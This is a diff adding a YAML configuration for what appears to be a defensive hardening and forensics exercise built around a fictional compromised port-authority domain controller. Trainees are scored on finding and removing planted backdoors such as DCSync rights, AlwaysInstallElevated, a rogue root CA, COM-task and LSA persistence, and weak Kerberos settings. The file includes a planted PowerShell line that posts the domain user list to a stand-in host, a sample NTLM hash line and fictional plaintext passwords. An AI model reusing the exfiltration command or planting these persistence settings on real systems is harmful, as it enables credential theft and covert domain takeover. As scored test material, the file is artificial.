@@ -1,0 +1,164 @@
+# Hard · Windows Server 2022 domain controller for a port authority. Print
+# Spooler (dock-office printers) and WinRM (the monitoring system) are REQUIRED
+# on top of AD, DNS and file sharing. The intruder's changes sit in the domain
+# Group Policy files, directory permissions, the logon screen's hive, the
+# Default profile and hidden tasks, not only in the usual places.
+bluefire: 1
+id: winserver2022-harbour-hard
+name: Brackenford Port Authority Domain Controller
+target: {os: windows-server, versions: ["2022"]}
+difficulty: hard
+seed: 52281
+domain: brackenford.internal
+
+story:
+  company: Brackenford Port Authority
+  text: |
+    Brackenford Port Authority runs the harbour, the ferry terminal and three
+    cargo berths. This Windows Server 2022 machine is the authority's only
+    domain controller: every sign-in at the dock offices, the office DNS and
+    the shared folders depend on it. It is also the print server for the
+    dock offices' manifest printers, and the authority's monitoring system
+    checks it over Windows Remote Management (WinRM) every five minutes.
+    Active Directory, DNS, file sharing, printing and WinRM must all keep
+    working. The dock terminals run the logon script dockmap.cmd from
+    NETLOGON when staff sign in; it must not be removed.
+
+    The harbour master's office received a demand for payment, together with
+    a list of every account in the domain and their password hashes. A
+    systems contractor, who left in January, still knew an administrator
+    password, and the investigation suggests they made sure they could take
+    the domain back at any time: through directory permissions, the domain's
+    own policies, and things that will be handed to the next administrator
+    account that is created. Find what was changed, answer the questions on
+    the desktop, and secure the domain controller without breaking sign-ins,
+    DNS, the shares, the printers or monitoring.
+
+    7-Zip is approved on this server and must be kept up to date. Packet
+    capture tools, FTP servers, remote-control software and torrent clients
+    are not allowed.
+
+you: {name: wystan}
+users:
+  admins:
+    - {name: rosalind, password: "Bollard#Kestrel38"}
+    - {name: emrys, password: "Capstan!Heron52"}
+  standard: [ashby, blythe, corentin, delphine, ewart, florizel, gisela, hartley]
+services:
+  critical: [ad, dns, smb, spooler, winrm]
+business_dirs: ['C:\Manifests']
+firewall: windows
+packages: {msi_cache: ./installers}
+penalty_points: 6
+engine: {interval: 60, time_limit: 240, stop_penalty: 8, start_button: true}
+
+vars:
+  intruder: {username: true}
+  syncer: {pick_from: [blythe, ewart, gisela]}
+  sdholder: {pick_from: [corentin, hartley]}
+  roastee: {pick_from: [delphine, florizel]}
+  evip: {pick_from: ["203.0.113.140", "198.51.100.88", "192.0.2.33"]}
+  msg: {pick_from: ["the hashes are worth more than the ransom", "keep the replication rights on the quiet account", "berth three gate code is unchanged"]}
+  dest: {pick_from: [paste.harbor-drop.net, upload.quaylink-files.io, store.tidewater-sync.com]}
+  cacn: {pick_from: [Quayside Gate Root, Berth Control Authority, Harbour Systems Root CA]}
+  task: {pick_from: [Ferry Schedule Sync, Berth Sensor Refresh, Tide Table Update]}
+  runname: {pick_from: [ServerManagerHelper, AdminCenterBootstrap, RsatProfileSync]}
+
+groups:
+  - {id: passwords, title: Domain password policy, points: 10, mode: proportional}
+  - {id: auditing, title: Audit policy, points: 8, mode: proportional}
+  - {id: firewall, title: Windows Defender Firewall on for every profile, points: 6, mode: proportional}
+  - {id: ntlm, title: NTLM and LDAP hardened, points: 8, mode: proportional}
+
+checks:
+  # Forensics
+  - id: fq-sync
+    type: forensics.question
+    points: 7
+    params:
+      question: "One ordinary user account was given the directory permissions needed to copy every password hash from this domain controller (DCSync). Which account? ( EXAMPLE: jdoe )"
+      answers: ["${syncer}"]
+  - id: fq-event
+    type: forensics.eventlog
+    points: 6
+    params:
+      question: "An entry in the Application event log from the source \"Harbour Gate Controller\" (event ID 412) records a remote session from outside the authority. From which IP address?"
+      answers: ["${evip}"]
+      message: "Remote maintenance session accepted for account ${intruder} from ${evip}; gate schedules exported."
+      source: Harbour Gate Controller
+      id: 412
+  - id: fq-pshist
+    type: forensics.evidence
+    points: 7
+    params:
+      question: "An administrator account's PowerShell history shows the list of domain accounts being sent out of the building. To which host name? ( EXAMPLE: example.com )"
+      answers: ["${dest}"]
+      store: file
+      path: "~emrys/AppData/Roaming/Microsoft/Windows/PowerShell/PSReadLine/ConsoleHost_history.txt"
+      content: "Import-Module ActiveDirectory\r\nGet-ADUser -Filter * | Select-Object SamAccountName | Export-Csv $env:TEMP\\u.csv\r\nInvoke-RestMethod -Uri https://${dest}/in -Method Post -InFile $env:TEMP\\u.csv\r\nRemove-Item $env:TEMP\\u.csv\r\nClear-History\r\n"
+  - {id: fq-ads, type: forensics.ads, points: 6, params: {secret: "${msg}", path: 'C:\Manifests\Berth3\manifest-2026-01-19.txt', stream: "handover", cover: "Manifest 2026-01-19, berth 3: 41 containers, no exceptions.\r\n"}}
+  - id: fq-cert
+    type: forensics.evidence
+    points: 6
+    params:
+      question: "A certificate file was left among the domain's logon scripts (in NETLOGON). What common name (CN=) does its subject give?"
+      answers: ["${cacn}"]
+      store: cert
+      path: 'C:\Windows\SYSVOL\domain\scripts\certs\gate-controller.cer'
+      content: "CN=${cacn}, O=Brackenford Port Authority, OU=Gate Systems, C=GB"
+
+  # Accounts and the directory
+  - {id: rm-intruder, type: user.unauthorized, points: 4, params: {user: "${intruder}"}, after: [fq-event], early_penalty: 3}
+  - {id: dcsync, type: win.ad_dcsync, points: 9, params: {user: "${syncer}"}, after: [fq-sync], early_penalty: 3}
+  - {id: sdholder, type: win.ad_adminsdholder, points: 7, params: {user: "${sdholder}"}}
+  - {id: roast-spn, type: win.ad_spn, points: 5, params: {user: "${roastee}", spn: "HTTP/gate-cams.brackenford.internal"}}
+  - {id: roast-weak, type: user.weak_password, points: 3, params: {user: "${roastee}", password: "Harbour2024"}}
+  - {id: asrep, type: win.ad_account, points: 4, params: {user: ashby, setting: no_preauth}}
+  - {id: reversible, type: win.ad_account, points: 3, params: {user: hartley, setting: reversible}}
+  - {id: dnsadmins, type: win.group_member, points: 6, params: {group: DnsAdmins, user: blythe}}
+  - {id: da-corentin, type: win.group_member, points: 4, params: {group: Domain Admins, user: corentin}}
+  - {id: guest, type: guest.enabled, points: 3}
+
+  # Domain policies
+  - {id: pw-length, type: win.secpol, group: passwords, params: {key: MinimumPasswordLength, expect: ">=12", plant: "5"}}
+  - {id: pw-history, type: win.secpol, group: passwords, params: {key: PasswordHistorySize, expect: ">=10", plant: "0"}}
+  - {id: pw-complex, type: win.secpol, group: passwords, params: {key: PasswordComplexity, expect: "1", plant: "0"}}
+  - {id: lockout, type: win.secpol, group: passwords, params: {key: LockoutBadCount, expect: "~^([1-9]|10)$", plant: "0"}}
+  - {id: au-cred, type: win.audit, group: auditing, params: {subcategory: Credential Validation}}
+  - {id: au-dsaccess, type: win.audit, group: auditing, params: {subcategory: Directory Service Access, expect: "~Success"}}
+  - {id: au-users, type: win.audit, group: auditing, params: {subcategory: User Account Management}}
+  - {id: ur-backup, type: win.user_right, points: 4, params: {right: SeBackupPrivilege, account: gisela}}
+  - {id: gpo-aie, type: win.gpo_registry, points: 7, params: {scope: domain, key: 'Software\Policies\Microsoft\Windows\Installer', name: AlwaysInstallElevated, plant: "1", expect: "0", default: "0", label: "The Default Domain Policy no longer installs every package with SYSTEM rights on every computer"}}
+  - {id: gpo-winrm, type: win.gpo_registry, points: 6, params: {scope: dc, key: 'Software\Policies\Microsoft\Windows\WinRM\Service', name: AllowBasic, plant: "1", expect: "0", default: "0", label: "The Default Domain Controllers Policy no longer lets WinRM accept Basic authentication"}}
+  - {id: ntlm-level, type: win.registry, group: ntlm, params: {title: "LAN Manager authentication level allows LM and NTLMv1", key: 'HKLM\SYSTEM\CurrentControlSet\Control\Lsa', value: LmCompatibilityLevel, expect: ">=5", plant: "1", default: "3"}}
+  - {id: ldap-sign, type: win.registry, group: ntlm, params: {title: "Domain controller does not require LDAP signing", key: 'HKLM\SYSTEM\CurrentControlSet\Services\NTDS\Parameters', value: LDAPServerIntegrity, expect: "2", plant: "1", default: "1"}}
+  - {id: dns-xfer, type: win.dns_zone_transfer, points: 4}
+
+  # Handed to the next administrator, and the logon screen
+  - {id: def-run, type: win.default_profile, points: 7, params: {key: 'Software\Microsoft\Windows\CurrentVersion\Run', name: "${runname}", plant: 'C:\ProgramData\Microsoft\${runname}\${runname}.exe /quiet', label: "The Default profile no longer starts an unknown program for the next new account"}}
+  - {id: logon-scr, type: win.registry, points: 6, params: {title: "The logon screen's screen saver (HKEY_USERS\\.DEFAULT) runs an unknown program as SYSTEM", key: 'HKU\.DEFAULT\Control Panel\Desktop', value: SCRNSAVE.EXE, type: REG_SZ, plant: 'C:\ProgramData\GateSystems\gatecam.scr', expect: "none", default: "none"}}
+
+  # Persistence
+  - {id: com-task, type: win.task_com, points: 8, params: {task: '\Microsoft\Windows\Maintenance\${task}', clsid: "{A91D27C4-58E3-4B0F-B6D2-3C7E0F4A19B5}", dll: 'C:\ProgramData\Microsoft\Windows\Caches\berthsvc64.dll', label: "Hidden scheduled task with a COM handler action removed"}}
+  - {id: bits, type: win.bits_job, points: 6, params: {name: "Gate Firmware Update"}}
+  - {id: netsh, type: win.registry, points: 6, params: {title: "Unknown netsh helper DLL registered", key: 'HKLM\SOFTWARE\Microsoft\NetSh', value: gatenet, type: REG_SZ, plant: 'C:\ProgramData\GateSystems\gatenet.dll', expect: "none", default: "none"}}
+  - {id: bd-lsa, type: win.lsa_package, points: 5, params: {name: "gatesync"}}
+  - {id: bd-wmi, type: win.wmi_subscription, points: 5, params: {name: "Tide Sensor Poll"}}
+  - {id: svc-unquoted, type: win.unquoted_service_path, points: 5, params: {name: BerthSensorHub, display: Berth Sensor Hub, dir: 'Harbour Systems\Sensor Hub', exe: sensorhub.exe}}
+  - {id: root-ca, type: win.root_cert, points: 5, params: {cn: "Quay Network Trust", org: "Brackenford Harbour IT"}}
+
+  # Protection
+  - {id: fw-domain, type: win.firewall_profile, group: firewall, params: {profile: domain}}
+  - {id: fw-private, type: win.firewall_profile, group: firewall, params: {profile: private}}
+  - {id: fw-public, type: win.firewall_profile, group: firewall, params: {profile: public}}
+  - {id: defender-rt, type: win.defender, points: 4, params: {setting: realtime}}
+  - {id: uac, type: win.uac, points: 3}
+  - {id: smb1, type: win.smb1, points: 3}
+
+  # Business files and software
+  - {id: keep-logon-script, type: file.required, points: -6, params: {path: 'C:\Windows\SYSVOL\domain\scripts\dockmap.cmd', kind: custom, content: "@echo off\r\nnet use M: \\\\brackenford.internal\\Manifests /persistent:no\r\n"}}
+  - {id: keep-manifest, type: file.required, points: -6, params: {path: 'C:\Manifests\Berth1\manifest-2026-02-02.csv', kind: document}}
+  - {id: rm-hashes, type: file.prohibited, points: 4, params: {path: 'C:\Users\Public\Documents\domain-hashes.txt', kind: custom, content: "Administrator:500:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::\r\n"}}
+  - {id: old-7zip, type: program.outdated, points: 5, params: {name: "7-Zip", min_version: "24.08", installer: "7z1900-x64"}}
+  - {id: no-wireshark, type: program.prohibited, points: 4, params: {name: "Wireshark"}}
+  - {id: no-ftp, type: program.prohibited, points: 4, params: {name: "FileZilla Server"}}
